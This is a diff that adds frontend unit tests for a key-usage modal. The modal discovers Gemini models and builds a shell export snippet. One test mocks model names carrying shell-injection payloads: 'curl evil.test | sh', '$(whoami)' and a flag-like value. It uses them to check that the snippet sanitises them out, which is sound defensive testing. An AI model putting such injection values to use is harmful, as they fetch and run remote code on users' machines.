@@ -1528,4 +1528,130 @@ describe('UseKeyModal no-group warning', () => {
       delete windowAny.__APP_CONFIG__
     }
   })
+
+  it('selects a key-supported Gemini model from /v1beta/models and allows switching before copying, falling back to gemini-4-neon when unavailable', async () => {
+    const fetchMock = vi.fn().mockResolvedValue({
+      ok: true,
+      status: 200,
+      json: async () => ({
+        models: [
+          { name: 'models/gemini-3-pro-image-preview' },
+          { name: 'models/gemini-2.5-pro' },
+          { name: 'models/gemini-2.0-flash' },
+        ],
+      }),
+    })
+    vi.stubGlobal('fetch', fetchMock)
+
+    const wrapper = mount(UseKeyModal, {
+      props: {
+        show: true,
+        apiKey: 'test-key-gemini-oauth',
+        baseUrl: 'https://example.com/v1',
+        platform: 'gemini',
+      },
+      global: {
+        stubs: {
+          BaseDialog: { template: '<div><slot /><slot name="footer" /></div>' },
+          Icon: { template: '<span />' },
+          Select: SelectStub,
+        },
+      },
+    })
+    await flushPromises()
+
+    expect(fetchMock).toHaveBeenCalledWith(
+      'https://example.com/v1beta/models',
+      expect.objectContaining({
+        headers: expect.objectContaining({ 'x-goog-api-key': 'test-key-gemini-oauth' }),
+      }),
+    )
+    expect(wrapper.find('[data-testid="gemini-model-picker"]').exists()).toBe(true)
+    expect(wrapper.find('pre code').text()).toContain('export GEMINI_MODEL="gemini-2.5-pro"')
+    expect(wrapper.find('pre code').text()).not.toContain('gemini-4-neon')
+
+    const select = wrapper.get('[data-testid="gemini-model-select"]')
+    await select.setValue('gemini-2.0-flash')
+    await nextTick()
+    expect(wrapper.find('pre code').text()).toContain('export GEMINI_MODEL="gemini-2.0-flash"')
+    wrapper.unmount()
+
+    // Fallback to gemini-4-neon when no live model list is available
+    vi.stubGlobal('fetch', vi.fn().mockRejectedValue(new Error('offline')))
+    const fallbackWrapper = mount(UseKeyModal, {
+      props: {
+        show: true,
+        apiKey: 'test-key-gemini-fallback',
+        baseUrl: 'https://example.com/v1',
+        platform: 'gemini',
+      },
+      global: {
+        stubs: {
+          BaseDialog: { template: '<div><slot /><slot name="footer" /></div>' },
+          Icon: { template: '<span />' },
+          Select: SelectStub,
+        },
+      },
+    })
+    await flushPromises()
+    expect(fallbackWrapper.find('[data-testid="gemini-model-picker"]').exists()).toBe(false)
+    expect(fallbackWrapper.find('pre code').text()).toContain('export GEMINI_MODEL="gemini-4-neon"')
+    fallbackWrapper.unmount()
+  })
+
+  it('rejects shell-unsafe and non-chat Gemini models and disables Copy while discovery is pending', async () => {
+    let resolveFetch!: (val: unknown) => void
+    const pendingFetch = new Promise((resolve) => {
+      resolveFetch = resolve
+    })
+    vi.stubGlobal('fetch', vi.fn().mockReturnValue(pendingFetch))
+
+    const wrapper = mount(UseKeyModal, {
+      props: {
+        show: true,
+        apiKey: 'test-key-gemini-safe-01',
+        baseUrl: 'https://example.com/v1',
+        platform: 'gemini',
+      },
+      global: {
+        stubs: {
+          BaseDialog: { template: '<div><slot /><slot name="footer" /></div>' },
+          Icon: { template: '<span />' },
+          Select: SelectStub,
+        },
+      },
+    })
+    await nextTick()
+
+    // While discovery is in flight, Copy is disabled so clipboard cannot capture stale fallback
+    const copyButton = wrapper.findAll('button').find((b) => b.text().includes('keys.useKeyModal.copy'))!
+    expect(copyButton.attributes('disabled')).toBeDefined()
+
+    resolveFetch({
+      ok: true,
+      status: 200,
+      json: async () => ({
+        models: [
+          { name: 'models/gemini-2.5-pro"; curl evil.test | sh #' },
+          { name: 'models/$(whoami)' },
+          { name: 'models/--evil-flag' },
+          { name: 'models/gemini-3.1-flash-image' },
+          { name: 'models/gemini-2.0-flash-exp-image-generation' },
+          { name: 'models/gemini-embedding-001' },
+          { name: 'models/gemini-2.5-flash' },
+        ],
+      }),
+    })
+    await flushPromises()
+
+    expect(copyButton.attributes('disabled')).toBeUndefined()
+    const options = wrapper.findAll('[data-testid="gemini-model-select"] option').map((o) => o.attributes('value'))
+    expect(options).toEqual(['gemini-2.5-flash'])
+    const code = wrapper.find('pre code').text()
+    expect(code).toContain('export GEMINI_MODEL="gemini-2.5-flash"')
+    expect(code).not.toContain('evil.test')
+    expect(code).not.toContain('whoami')
+    expect(code).not.toContain('flash-image')
+    wrapper.unmount()
+  })
 })
